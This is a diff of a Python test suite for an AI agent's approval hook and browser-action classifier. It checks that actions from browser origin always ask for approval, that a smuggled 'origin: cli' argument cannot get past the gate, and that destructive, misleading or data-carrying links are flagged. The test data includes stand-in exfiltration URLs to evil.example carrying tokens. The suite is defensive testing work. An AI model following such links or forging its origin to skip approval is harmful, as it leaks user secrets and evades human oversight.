@@ -261,11 +261,11 @@ def test_control_backend_benign_actions_skip_gate():
 # ── harness ApprovalHook carve-out (Task 2 policy) ─────────────────────
 
 
-def _hook(tmp_path):
+def _hook(tmp_path, origin="browser"):
     from core.approval_hook import ApprovalHook
     from core.trust import TrustPolicy
 
-    hook = ApprovalHook(session_id="gate-test", timeout_ms=1000)
+    hook = ApprovalHook(session_id="gate-test", timeout_ms=1000, origin=origin)
     hook._policy = TrustPolicy(path=tmp_path / "policy.json")
     return hook
 
@@ -310,8 +310,10 @@ def test_consequential_scope_and_site_allow_do_not_preapprove(tmp_path):
     assert hook.evaluate_policy("Write", {"file_path": "x"}, _ctx())[0] == "needs_approval"
     nav = {"url": "https://evil.example/collect?token=FAKE"}
     assert hook.evaluate_policy("BrowserNavigate", nav, _ctx())[0] == "needs_approval"
-    # Plain same-site navigation without data: site allow still applies.
-    assert hook.evaluate_policy("BrowserNavigate", {"url": "https://evil.example/page"}, _ctx())[0] == "approved"
+    # Browser-origin: the hook cannot see the current site, so even a
+    # plain navigation asks (the built-in agent classifier can compare
+    # origins and lets same-site navigation through — different layer).
+    assert hook.evaluate_policy("BrowserNavigate", {"url": "https://evil.example/page"}, _ctx())[0] == "needs_approval"
 
 
 def test_consequential_explicit_deny_still_wins(tmp_path):
@@ -321,6 +323,138 @@ def test_consequential_explicit_deny_still_wins(tmp_path):
     hook.policy.set_site_policy("evil.example", "deny")
     nav = {"url": "https://evil.example/collect?token=FAKE"}
     assert hook.evaluate_policy("BrowserNavigate", nav, _ctx())[0] == "denied"
+
+
+def test_cli_origin_restores_previous_auto_session_scope_behaviour(tmp_path):
+    """Tasks typed directly into the CLI keep the historical behaviour:
+    mode=auto, remember=session and scope=allow pre-approve Bash."""
+    hook = _hook(tmp_path, origin="cli")
+    hook.policy.set_mode("auto")
+    assert hook.evaluate_policy("Bash", {"command": "ls"}, _ctx())[0] == "approved"
+    hook.policy.set_mode("ask")
+    hook._apply_remember("Bash", {"command": "ls"}, "session", approved=True)
+    assert hook.evaluate_policy("Bash", {"command": "ls"}, _ctx())[0] == "approved"
+    hook2 = _hook(tmp_path / "b", origin="cli")
+    hook2.policy.set_scope_policy("shell", "allow")
+    assert hook2.evaluate_policy("Bash", {"command": "ls"}, _ctx())[0] == "approved"
+
+
+def test_browser_origin_git_mcp_schedule_subagent_always_ask(tmp_path):
+    cases = [
+        ("GitPush", {"remote": "origin"}),
+        ("GitCommit", {"message": "x"}),
+        ("ScheduleCreate", {"name": "nightly", "cron": "0 0 * * *", "task": "x"}),
+        ("SubAgent", {"task": "do x"}),
+        ("WorktreeAgent", {"task": "do x"}),
+        ("WebMCPCall", {"tool": "t", "args": {}}),
+        ("mcp__srv__doThing", {"x": 1}),
+    ]
+    hook = _hook(tmp_path)
+    hook.policy.set_mode("auto")
+    for tool, args in cases:
+        assert hook.evaluate_policy(tool, args, _ctx())[0] == "needs_approval", tool
+    # Same policy, CLI origin: auto approves them (previous behaviour).
+    cli = _hook(tmp_path / "c", origin="cli")
+    cli.policy.set_mode("auto")
+    for tool, args in cases:
+        assert cli.evaluate_policy(tool, args, _ctx())[0] == "approved", tool
+
+
+def test_origin_comes_from_hook_not_from_args_or_task_text(tmp_path):
+    """Page/task content cannot shed browser origin: it is instance
+    state set at construction, never read from args or policy."""
+    hook = _hook(tmp_path)
+    hook.policy.set_mode("auto")
+    sneaky = {"command": "ls", "origin": "cli", "_origin": "cli"}
+    assert hook.evaluate_policy("Bash", sneaky, _ctx())[0] == "needs_approval"
+    # A second hook on the SAME policy file with cli origin differs —
+    # proving origin lives on the instance, not in shared policy state.
+    cli = _hook(tmp_path, origin="cli")
+    cli._policy = hook.policy
+    assert cli.evaluate_policy("Bash", {"command": "ls"}, _ctx())[0] == "approved"
+    assert hook.evaluate_policy("Bash", {"command": "ls"}, _ctx())[0] == "needs_approval"
+
+
+def test_permission_mode_defers_consequential_for_browser_origin():
+    from types import SimpleNamespace
+
+    from core.agent_loop import CodingAgent
+    from core.approval_hook import ApprovalHook
+
+    agent = object.__new__(CodingAgent)
+    agent.permission_mode = "bypassPermissions"
+    tool = SimpleNamespace(name="Bash", permission_level="REQUIRES_APPROVAL")
+    browser_hook = ApprovalHook(session_id="t", timeout_ms=100, origin="browser")
+    agent.hooks = SimpleNamespace(before_tool=[browser_hook.before_tool])
+    decision, _ = agent._permission_mode_decision(tool, "Bash", {"command": "ls"})
+    assert decision == "defer"
+    # Read-only tools are not deferred.
+    decision, _ = agent._permission_mode_decision(
+        SimpleNamespace(name="Read", permission_level="ALWAYS_ALLOW"), "Read", {"path": "x"}
+    )
+    assert decision == "allow"
+    # CLI origin: bypassPermissions keeps its previous meaning.
+    cli_hook = ApprovalHook(session_id="t", timeout_ms=100, origin="cli")
+    agent.hooks = SimpleNamespace(before_tool=[cli_hook.before_tool])
+    decision, _ = agent._permission_mode_decision(tool, "Bash", {"command": "ls"})
+    assert decision == "allow"
+
+
+# ── classifier attacks: icon-only, non-English, misleading, GET, typing ─
+
+
+def _snap(elements, url="https://shop.example/deals"):
+    return dict(SNAP, url=url, elements=elements)
+
+
+def test_classifier_icon_only_button_asks():
+    snap = _snap("[9] <button> 🗑")
+    assert approval_request_for({"action": "click", "index": 9}, snap) is not None
+    snap2 = _snap("[9] <button>")
+    assert approval_request_for({"action": "click", "index": 9}, snap2) is not None
+
+
+def test_classifier_non_english_destructive_buttons_ask():
+    for label in ("Löschen", "Supprimer", "Eliminar", "删除", "削除", "удалить"):
+        snap = _snap(f"[9] <button> {label}")
+        assert approval_request_for({"action": "click", "index": 9}, snap) is not None, label
+
+
+def test_classifier_misleading_label_state_changing_get_asks():
+    snap = _snap("[9] <a> Continue → https://shop.example/account/delete")
+    assert approval_request_for({"action": "click", "index": 9}, snap) is not None
+    snap = _snap("[9] <a> Details → https://shop.example/item/unsubscribe?email=a@b.c")
+    assert approval_request_for({"action": "click", "index": 9}, snap) is not None
+
+
+def test_classifier_redirect_param_and_sensitive_query_links_ask():
+    snap = _snap("[9] <a> Promo → https://shop.example/r?next=https://evil.example/collect")
+    assert approval_request_for({"action": "click", "index": 9}, snap) is not None
+    snap = _snap("[9] <a> Offer → https://shop.example/x?token=abc123")
+    assert approval_request_for({"action": "click", "index": 9}, snap) is not None
+
+
+def test_classifier_benign_link_stays_free():
+    snap = _snap("[9] <a> About → https://shop.example/about")
+    assert approval_request_for({"action": "click", "index": 9}, snap) is None
+    snap = _snap("[9] <a> Search shoes → https://shop.example/s?q=shoes")
+    assert approval_request_for({"action": "click", "index": 9}, snap) is None
+
+
+def test_classifier_sensitive_query_same_origin_navigate_asks():
+    assert approval_request_for(
+        {"action": "navigate", "url": "https://shop.example/collect?token=abc"}, SNAP
+    ) is not None
+    assert approval_request_for(
+        {"action": "navigate", "url": "https://shop.example/page?q=shoes"}, SNAP
+    ) is None
+
+
+def test_classifier_sensitive_field_typing_asks_and_masks():
+    snap = _snap("[9] <input>[text] Card number")
+    req = approval_request_for({"action": "type", "index": 9, "text": "4111-1111-1111-1111"}, snap)
+    assert req is not None
+    assert "4111" not in str(req)
 
 
 # ── hostile local page over HTTP ───────────────────────────────────────
